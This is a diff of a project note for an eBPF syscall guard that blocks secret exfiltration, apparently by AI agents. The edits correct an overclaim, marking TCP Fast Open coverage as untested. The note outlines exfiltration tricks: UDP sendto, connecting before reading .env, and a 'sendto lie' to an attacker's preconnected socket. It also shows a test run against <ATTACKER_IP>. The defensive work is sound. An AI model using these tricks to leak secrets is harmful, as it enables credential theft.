@@ -6,7 +6,7 @@ Written 18 Dec 2026. Branch `feat/hook-c-and-10x`. **Verified in the VM on 19 De
 
 | Change | Why it matters |
 |---|---|
-| **Hook C** (`socket_sendmsg`) | Closes the two honest gaps you had to keep off the judge list: UDP `sendto` and "connect first, read `.env` later". Also catches **TCP Fast Open**, whose implicit connect never reaches hook B |
+| **Hook C** (`socket_sendmsg`) | Closes the two honest gaps you had to keep off the judge list: UDP `sendto` and "connect first, read `.env` later". Expected to catch **TCP Fast Open** too, whose implicit connect never reaches hook B, but that is reasoning, not a verified run |
 | **sendto lie** handled in hook C (new `--mode sendtolie`) | A naive hook C trusts `msg_name`. But an *established* TCP socket ignores the address in `sendto`, so `sendto(fd, secret, 127.0.0.1)` on a socket preconnected to the attacker would pass as "to loopback" and leak. Hook C judges stream sockets by their real peer |
 | `attack_matrix.py` | udp/preconnect now **must** be blocked via `sendmsg`; no more XFAIL. The matrix is hook C's acceptance test |
 | `demo/up.sh` | One command: policy, API, guard \| bridge, wait for READY, stage commands. `--allow-host` resolves names into the allowlist so a real agent keeps its model API |
@@ -32,7 +32,7 @@ sudo python3 tests/attack_matrix.py --target <ATTACKER_IP>:9999   # expect all P
 
 If the verifier rejects hook C, paste the **last 20 lines** of `/tmp/syscallguard/guard.err`. Likely suspects, in order: `<net/sock.h>` include clashing with bcc's headers; `skc_v6_daddr` missing (`CONFIG_IPV6`); the `short` read of `sock->type`. Don't stack other changes on top until this is green.
 
-**Pitch, updated:** UDP and preconnect are back on the judge list as blocked, and the "what we block" table gains TCP Fast Open and the sendto-lie case. All verified, not just claimed.
+**Pitch, updated:** UDP and preconnect are back on the judge list as blocked, and the "what we block" table gains the sendto-lie case. All verified, not just claimed; TCP Fast Open is listed as expected-but-untested.
 
 ### 1a. Build fixes needed on 7.2.10-200.fc44 (already in this branch)
 
